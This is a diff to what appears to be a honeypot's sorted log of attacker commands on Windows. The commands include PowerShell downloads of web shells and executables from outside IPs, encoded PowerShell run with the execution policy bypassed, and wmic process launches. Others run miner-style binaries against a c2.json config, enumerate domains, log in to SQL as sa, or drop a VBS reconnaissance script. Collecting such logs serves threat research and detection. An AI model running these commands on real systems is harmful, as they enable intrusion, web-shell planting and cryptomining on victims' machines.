@@ -1095,6 +1095,7 @@ C:\Windows\Temp\m8d178c7a.exe
 C:\Windows\Temp\m8d6a00fa.exe
 copy /y C:\Windows\Temp\_dl.tmp C:\Windows\Temp\SyncHost.exe
 del C:\Windows\Temp\_nmsjs_ctr.txt 2^>nul
+dir /b /s C:\Windows\WinSxS\*.aspx
 dir /s /b /a-d "C:\web\.git\config" "C:\web\*.zip" "C:\web\*.bak" "C:\web\*.old" "C:\web\*.7z" "C:\web\*.rar" 2>nul
 dir /s /b /a-d "C:\www\.git\config" "C:\www\*.zip" "C:\www\*.bak" "C:\www\*.old" "C:\www\*.7z" "C:\www\*.rar" 2>nul
 dir /s /b /a-d "D:\web\.git\config" "D:\web\*.zip" "D:\web\*.bak" "D:\web\*.old" "D:\web\*.7z" "D:\web\*.rar" 2>nul
@@ -1188,6 +1189,7 @@ net use * /delete /y
 net user svcsqlagent /domain
 netsh winhttp show proxy
 nltest /dsgetdc:<honeypot>
+ping -n 1 -w 2000 nginx-forwarding-production.up.railway.app
 powershell -NoP -Command "iwr http://203.194.113.6:18099/s.aspx -OutFile C:\inetpub\wwwroot\s.aspx"
 powershell -NoProfile -EncodedCommand JAB0AD0ARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAHIAZQBjAHYAXwBhAGwAaQB2AGUALgB0AHgAdAAnACAALQBSAGEAdwAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAFIARQBDAFYAPQBbACcAIAArACAAWwBzAHQAcgBpAG4AZwBdACQAdAAgACsAIAAnAF0AJwApAAoA
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAF
@@ -1439,7 +1441,6 @@ net config workstation
 net use \\<honeypot>\IPC$ /user:<honeypot>\svcsqlagent <canary>
 net use \\DEN-DC-01\IPC$ /user:<honeypot>\svciis "<canary>"
 net user svcbackup /domain
-ping -n 1 -w 2000 nginx-forwarding-production.up.railway.app
 powershell -NoP -Command "Add-Content -Path 'C:\Windows\Temp\psl.b64' -Value '<base64 blob>' -NoNewline -Encoding
 powershell -NoP -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAG8APQBAACgAKQAKAHQAcgB5ACAAewAKACQAZABlACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEQAaQByAGUAYwB0AG8AcgB5
 powershell -NoProfile -Command echo NMSgjqza
@@ -1453,6 +1454,7 @@ powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZg
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBmAG8AcgBlAGEAYwBoACgAJABpAHQAIABpAG4AIABAACgAQAAoACcAaAB0AHQAcAA6AC8ALwBkAGUAbgAtAHYAYgByAC0AMAAxADoAOQAzADkAMgAvAC
 powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAFAAQwBWAEEASQBGAEIAaABaADIAVQBnAFQARwBGAHUAWgAzAFYAaABaADIAVQA5AEkAawBNAGoASQBpAEEAbABQAGcAbwA4AEoAVQBBAGcAUwBXADEAdwBiAD
 powershell -NoProfile -EncodedCommand dAByAHkAIAB7AAoAIAAgACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBvAGMAawBlAHQAcwAuAFQAYwBwAEMAbABpAGUAbgB0AAoAIAAgACQAYwAuAEMAbwBuAG4AZQBjAHQAKAAnADEAMgA3AC4AMAAuADAALgAxACcALAA4AD
+powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIAAkAHAAIAA9ACAARwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBOAGEAbQBlACAAJwB4AGcAJwAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAALQBGAGkAcgBzAHQAIAAxADsAIABpAGYAIAAoACQAcAApACAAewAgACcAUABJAEQAOgAnACAAKwAgACQAcAAuAEkAZAAgAH0A
 reg query "HKLM\SYSTEM\CurrentControlSet\Services\CLFS" /s /v Mode
 reg query "HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication"
 sqlcmd -S <honeypot> -U sa -P P@ssw0rd -Q "select value,value_in_use from sys.configurations where name='show advanced options'" -h -1 -W
@@ -1543,6 +1545,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2c344.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2d78f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2e57e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2ead2.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2f235.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2f427.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w322fe.cmd"
@@ -1646,6 +1649,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wd73b0.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wdbad0.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we772e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we7f33.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we7f3f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wea2cb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\web073.cmd"
@@ -5956,7 +5960,6 @@ del C:\Windows\Temp
 dir
 dir /b "\\DEN-FS-01\C$\Windows\System32\Tasks"
 dir /b "\\DEN-VBR-01\C$\Program Files\Veeam\Backup and Replication"
-dir /b /s C:\Windows\WinSxS\*.aspx
 dir /s /b /a-d "C:\home\*" 2>nul
 dir /s /b /a-d "C:\home\.git\config" "C:\home\*.zip" "C:\home\*.bak" "C:\home\*.old" "C:\home\*.7z" "C:\home\*.rar" 2>nul
 dir /s /b /a-d "C:\sites\*" 2>nul
@@ -8188,7 +8191,6 @@ powershell -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAFMAMQ
 powershell -NoProfile -File C:\Windows\Temp\e.ps1
 powershell -c "iwr -uri http://45.86.69.110/ghost_pool.exe -outfile c:\programdata\svc-update.exe"; whoami
 powershell -c "start-process c:\programdata\svc-update.exe"; whoami
-powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIAAkAHAAIAA9ACAARwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBOAGEAbQBlACAAJwB4AGcAJwAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAALQBGAGkAcgBzAHQAIAAxADsAIABpAGYAIAAoACQAcAApACAAewAgACcAUABJAEQAOgAnACAAKwAgACQAcAAuAEkAZAAgAH0A
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z10.ps1
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z11.ps1
 powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z2.ps1
@@ -8307,6 +8309,7 @@ taskkill /f /im w0bc54.exe >nul 2>&1
 taskkill /f /im w0dbcd.exe >nul 2>&1
 taskkill /f /im w0e6c6.exe >nul 2>&1
 taskkill /f /im w0f511.exe >nul 2>&1
+taskkill /f /im w10f4b.exe >nul 2>&1
 taskkill /f /im w13aa3.exe >nul 2>&1
 taskkill /f /im w14a91.exe >nul 2>&1
 taskkill /f /im w14f9b.exe >nul 2>&1
@@ -8350,6 +8353,7 @@ taskkill /f /im w413d5.exe >nul 2>&1
 taskkill /f /im w4212a.exe >nul 2>&1
 taskkill /f /im w43e0c.exe >nul 2>&1
 taskkill /f /im w47850.exe >nul 2>&1
+taskkill /f /im w49779.exe >nul 2>&1
 taskkill /f /im w4c4a4.exe >nul 2>&1
 taskkill /f /im w4cea6.exe >nul 2>&1
 taskkill /f /im w4dfe7.exe >nul 2>&1
@@ -8539,6 +8543,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w23de8.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w24445.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w24787.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w25c01.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w2625d.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w26632.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w26817.cmd"
@@ -8586,6 +8591,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w430ad.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w435be.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w43e0c.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4572c.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w461fe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w46eb1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w47850.cmd"
@@ -8612,12 +8618,14 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w57148.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w584db.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5a2d4.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5c0ab.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5c406.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5c86a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5e344.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5f028.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5f856.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w6103e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w61472.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w615c6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w6170a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w62eb2.cmd"
@@ -8783,7 +8791,6 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we2b38.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we31a5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we4c78.cmd"
-%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we7f33.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we82ef.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wed81f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wef03f.cmd"
@@ -9374,6 +9381,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w24445.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w246ae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w24787.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w255fc.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w25c01.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2625d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26502.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26632.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9401,6 +9409,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w2c44c.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2d78f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2dcb6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2e57e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w2ead2.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2f235.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2f427.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2f9dd.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9445,6 +9454,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w42fae.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w430ad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w435be.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w43e0c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w4572c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w461fe.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w46eb1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w47850.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9484,6 +9494,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w57148.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w584db.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5976f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5a2d4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w5c0ab.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5c406.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5c86a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5cce8.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9494,6 +9505,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w5f856.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5f888.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w602cb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w6103e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w61472.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w615c6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w6170a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w62eb2.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -11809,6 +11821,7 @@ echo ewAwAH0AIAAgACAAIABIAG8AbQBlAEQAaQByAGUAYwB0AG8AcgB5ACAAIAAgACAAIAAgACAAIAA
 echo f0701f28 & del /q "%TEMP%\v3cd5e507d17f.vbs" 2>nul & echo.On Error Resume Next >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If WScript.Arguments.Count^<1 Then WScript.Quit 2 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Dim N,h,d,dom,cur,s,nb,wg,a,v,sh,dc,rdc,nc,i,j,ok,t,en,dis,unk,tries,pg,last,m,ap,aps,out,ln,cn,u,t0 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.N=WScript.Arguments(0):h="":d="" >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If WScript.Arguments.Count^>1 Then h=WScript.Arguments(1) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If WScript.Arguments.Count^>2 Then d=WScript.Arguments(2) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Sub W(ByVal k,ByVal v) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If IsNull(v) Then v="" >>"%TEMP%\v3cd5e507d17f.vbs" & echo.v=Replace(Replace(Replace(CStr(v),vbCr," "),vbLf," "),"|"," ") >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Len(v)^>240 Then v=Left(v,240) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.WScript.Echo N^&"|ADINT|"^&k^&"|"^&v >>"%TEMP%\v3cd5e507d17f.vbs" & echo.End Sub >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Function Q(ByVal ep) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Dim sq,rd >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Q=0:tries=tries+1 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Timer-t0^>30 Then last="LDAP attempt budget exhausted":Exit Function >>"%TEMP%\v3cd5e507d17f.vbs" & echo.sq="<"^&ep^&">;(objectCategory=computer);distinguishedName,userAccountControl;subtree" >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Err.Clear:Set rd=cn.Execute(sq) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Err.Number^<^>0 Then last=Err.Description:Exit Function >>"%TEMP%\v3cd5e507d17f.vbs" & echo.t=0:en=0:dis=0:unk=0 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Do While Not rd.EOF >>"%TEMP%\v3cd5e507d17f.vbs" & echo.t=t+1:Err.Clear:u=rd.Fields("userAccountControl").Value >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Err.Number=0 And Not IsNull(u) Then >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If (CLng(u) And 2)=2 Then dis=dis+1 Else en=en+1 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Else unk=unk+1:Err.Clear >>"%TEMP%\v3cd5e507d17f.vbs" & echo.End If >>"%TEMP%\v3cd5e507d17f.vbs" & echo.rd.MoveNext >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Err.Number^<^>0 Then last=Err.Description:Exit Function >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Loop >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If pg=0 And t^>=1000 Then last="unpaged LDAP result reached 1000":Exit Function >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Q=1 >>"%TEMP%\v3cd5e507d17f.vbs" & echo.End Function >>"%TEMP%\v3cd5e507d17f.vbs" & echo.dom="":cur="":s="":nb="":wg=False >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Err.Clear:Set a=CreateObject("ADSystemInfo") >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Err.Number=0 Then >>"%TEMP%\v3cd5e507d17f.vbs" & echo.cur=CStr(a.DomainDNSName):nb=CStr(a.DomainShortName) >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If cur^<^>"" Then dom=cur:s="adsi" >>"%TEMP%\v3cd5e507d17f.vbs" & echo.End If >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Err.Clear:Set v=GetObject("winmgmts:\\.\root\cimv2") >>"%TEMP%\v3cd5e507d17f.vbs" & echo.If Err.Number=0 Then >>"%TEMP%\v3cd5e507d17f.vbs" & echo.Set j=v.ExecQuery("SELECT Doma …
 echo f16274c8 & ipconfig /all & reg query "HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters" /s & net config workstation & echo f16274c8^|LOCALENV^|done
 echo f5f4002d & ipconfig /all & reg query "HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters" /s & net config workstation & echo f5f4002d^|LOCALENV^|done
+echo f91fc961
 echo fBOSLggAgBO+LwgAhBP+LQgAiBPCMAgAjBPHMAgAkBPMMAgAlBPRMA4AlRMAAAgAmBPWMBIAmROzLQgAnBPJLg4AnRMAAAgAoBPOLg4AoRMAAAgApBO/Lg4ApRMAAAgAqBO6LggAqROzLQgArBO1Lg4ArRMAAAgAsBPTLggAtBOwLggAuBOrLg4AuRMAAA4AvRMAAAgAwBOXLgIAwRPlMQgAxBPCMBIAxROzLQ4AyRMAAAg
 echo fQAgACAAIAAgAFUAcwBlAHIAQQBjAGMAbwB1AG4AdABDAG8AbgB0AHIAbwBsACAAIAAgADoAIAAoAHsAMQB9ACkAIAB7ADIAfQAAQ3sAMAB9ACAAIAAgACAARQB4AHQAcgBhAFMASQBEAEMAbwB1AG4AdAAgACAAIAAgACAAIAAgACAAOgAgAHsAMQB9AABDewAwAH0AIAAgACAAIABFAHgAdAByAGEAUwBJAEQAcwAgACA
 echo fQkAAAAAAwDGAXpe11GECQAAAAADAIYYjqDdAIYJAAAAAAMAxgGJXrtRiAkAAAAAAwDGAYRex1GNCQAAAAADAMYBel7XUZQJAAAAAAMAhhiOoN0AlgkAAAAAAwDGAYle31GYCQAAAAADAMYBhF7lUZkJAAAAAAMAxgF6XrNRnAkAAAAAAwCGGI6g3QCeCQAAAAADAMYBiV7vUaAJAAAAAAMAxgGEXvxRpAkAAAAAAwDGAXp
@@ -12604,6 +12617,7 @@ powershell -NoProfile -File C:\Windows\TEMP\w10.ps1 -Ctx zgrokXYZ 2>&1
 powershell -NoProfile -File C:\Windows\TEMP\w10.ps1 hello there 2>&1
 powershell -NoProfile -File C:\Windows\Temp\e2.ps1
 powershell -NoProfile -File C:\Windows\Temp\e3.ps1
+powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACcAMQBlAGUANAAzAGYAYwBhACcA
 powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACcAMwBkADkANwAyAGEANAA0ACcA
 powershell -ep Bypass -noni -o Text -enc JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAIABXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACcAZQA4AGUAMQBiADIAMwAyACcA
